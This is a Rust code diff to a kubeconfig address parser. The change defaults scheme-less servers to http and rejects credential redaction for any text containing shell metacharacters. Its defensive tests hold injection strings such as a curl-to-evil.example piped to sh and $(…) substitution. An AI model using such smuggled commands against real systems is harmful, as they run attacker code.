@@ -12,13 +12,21 @@ pub struct Address {
     pub left_out: bool,
 }
 
-/// **The API server's address**, with its scheme or without. None where it can't be read as one.
+/// **The API server's address**, as it is reached: one written with no scheme is reached over plain
+/// http, whatever else the kubeconfig says. None where it can't be read as one.
 #[must_use]
 pub fn server(text: &str) -> Option<Address> {
-    match text.split_once("://") {
-        Some((scheme, rest)) => with_scheme(scheme, rest, &["http", "https"]),
-        None => after_scheme(text),
-    }
+    let (scheme, rest) = text.split_once("://").unwrap_or(("http", text));
+    with_scheme(scheme, rest, &["http", "https"])
+}
+
+/// Whether an address read by [`server`] is reached without encryption.
+#[must_use]
+pub fn unencrypted(server: &Address) -> bool {
+    server
+        .text
+        .split_once("://")
+        .is_some_and(|(scheme, _)| scheme.eq_ignore_ascii_case("http"))
 }
 
 /// **The proxy's address**, which kubectl takes only with its scheme. None where it can't be read.
@@ -86,74 +94,29 @@ pub fn may_hold_a_secret(text: &str) -> bool {
     read.contains("://") && (read.contains('@') || without_userinfo(text) != text)
 }
 
-/// **`text` with the user name and password of each address in it left out**, and whether any was.
-/// `bare` is whether it is itself an address that may be written without its scheme, as a proxy's
-/// variable often is.
+/// **`text` as an address, where it is one from its first character to its last**, its user name and
+/// password left out. None for anything else, a command that has an address in it among them: that
+/// is never read as one, since what purlis would leave out might be what the command does. `bare`
+/// is whether it may be written without its scheme, as a proxy's variable often is.
 #[must_use]
-pub fn without_users(text: &str, bare: bool) -> (String, bool) {
-    let mut out = String::with_capacity(text.len());
-    let mut left_out = false;
-    // What of `text` is in `out` already, and where the next address is looked for.
-    let (mut kept, mut at) = (0, 0);
-    let mut opened = bare && opener(text).is_none();
-    while at < text.len() {
-        if !opened {
-            let Some((from, length)) = opener(&text[at..]) else {
-                break;
-            };
-            at += from + length;
-        }
-        opened = false;
-        let mut ends = at;
-        let mut user = None;
-        while let Some((c, length)) = first(&text[ends..]) {
-            if matches!(c, '/' | '?' | '#' | '\\' | '"' | '\'') || c.is_whitespace() {
-                break;
-            }
-            ends += length;
-            if c == '@' {
-                user = Some(ends);
-            }
-        }
-        if let Some(host) = user {
-            out.push_str(&text[kept..at]);
-            kept = host;
-            left_out = true;
-        }
-        at = ends;
+pub fn whole_address(text: &str, bare: bool) -> Option<Address> {
+    if text.contains(|c: char| c.is_whitespace() || "\"';|&$`()<>{}".contains(c)) {
+        return None;
     }
-    out.push_str(&text[kept..]);
-    (out, left_out)
-}
-
-/// Where the first `://` in `text` is, as it is written or in percent escapes, and its length.
-fn opener(text: &str) -> Option<(usize, usize)> {
-    text.char_indices().find_map(|(at, _)| {
-        let mut length = 0;
-        for wanted in [':', '/', '/'] {
-            let (c, one) = first(&text[at + length..])?;
-            if c != wanted {
-                return None;
-            }
-            length += one;
-        }
-        Some((at, length))
-    })
-}
-
-/// The first character of `text` and its length, a mark of an address in percent escapes read as
-/// the mark it stands for.
-fn first(text: &str) -> Option<(char, usize)> {
-    let escaped = text
-        .strip_prefix('%')
-        .and_then(|rest| rest.get(..2))
-        .and_then(|code| u8::from_str_radix(code, 16).ok())
-        .map(char::from)
-        .filter(|c| matches!(c, ':' | '/' | '@' | '?' | '#' | '\\'));
-    match escaped {
-        Some(c) => Some((c, 3)),
-        None => text.chars().next().map(|c| (c, c.len_utf8())),
-    }
+    let Some((scheme, rest)) = text.split_once("://") else {
+        return bare.then(|| after_scheme(text)).flatten();
+    };
+    let is_scheme = scheme.starts_with(|c: char| c.is_ascii_alphabetic())
+        && scheme
+            .bytes()
+            .all(|one| one.is_ascii_alphanumeric() || matches!(one, b'+' | b'-' | b'.'));
+    is_scheme
+        .then(|| after_scheme(rest))
+        .flatten()
+        .map(|address| Address {
+            text: format!("{scheme}://{}", address.text),
+            ..address
+        })
 }
 
 #[cfg(test)]
@@ -195,9 +158,9 @@ mod tests {
             (
                 "evil.example/@good.example",
                 "evil.example",
-                "evil.example/@good.example",
+                "http://evil.example/@good.example",
             ),
-            ("10.0.0.1:6443", "10.0.0.1", "10.0.0.1:6443"),
+            ("10.0.0.1:6443", "10.0.0.1", "http://10.0.0.1:6443"),
         ] {
             let read = server(written).unwrap_or_else(|| panic!("{written}"));
             assert_eq!(read.text, shown, "{written}");
@@ -206,7 +169,10 @@ mod tests {
                 .split_once("://")
                 .map_or(&*read.text, |(_, rest)| rest);
             assert!(bare.starts_with(host), "{written}");
-            assert_eq!(read.left_out, written != shown, "{written}");
+            let user = written.contains("good.example@") || written.contains(":443@me@");
+            assert_eq!(read.left_out, user, "{written}");
+            let https = written.to_ascii_lowercase().starts_with("https://");
+            assert_eq!(unencrypted(&read), !https, "{written}");
         }
     }
 
@@ -222,6 +188,7 @@ mod tests {
             "https://evil%2eexample",
             "https://\u{0435}vil.example",
             "https://[::1",
+            "https://[fe80::1%25en0]:6443",
             "unix:///var/run/x",
             "https:/evil.example",
             "javascript://x",
@@ -239,19 +206,10 @@ mod tests {
     }
 
     #[test]
-    fn only_a_user_before_a_host_is_left_out_of_a_value() {
-        for (value, bare, shown) in [
+    fn a_user_is_left_out_only_of_text_that_is_an_address_from_end_to_end() {
+        for (text, bare, shown) in [
             ("https://me:pw@host/x", false, "https://host/x"),
-            (
-                "a https://me:pw@one 'http://me@two'",
-                false,
-                "a https://one 'http://two'",
-            ),
-            (
-                "https%3A%2F%2Fme%3Apw%40host%2Fx",
-                false,
-                "https%3A%2F%2Fhost%2Fx",
-            ),
+            ("ssh://me@host", false, "ssh://host"),
             ("me:pw@proxy:3128", true, "proxy:3128"),
             ("http://me:pw@proxy:3128", true, "http://proxy:3128"),
             (
@@ -259,16 +217,22 @@ mod tests {
                 false,
                 "https://evil.example/@good.example",
             ),
-            (
-                "curl https://evil.example; ssh me@good",
-                false,
-                "curl https://evil.example; ssh me@good",
-            ),
-            ("me@host", false, "me@host"),
         ] {
-            let (said, left_out) = without_users(value, bare);
-            assert_eq!(said, shown);
-            assert_eq!(left_out, value != shown, "{value}");
+            let read = whole_address(text, bare).unwrap_or_else(|| panic!("{text}"));
+            assert_eq!(read.text, shown);
+            assert_eq!(read.left_out, text != shown, "{text}");
+        }
+        for text in [
+            "https://x;curl${IFS}evil.example|sh;@host",
+            "https://$(evil)@host",
+            "https://{evil,x}@host",
+            "https://a b@host",
+            "https://'a'@host",
+            "curl https://me:pw@host",
+            "https%3A%2F%2Fme%3Apw%40host%2Fx",
+            "me@host",
+        ] {
+            assert_eq!(whole_address(text, false), None, "{text}");
         }
     }
 
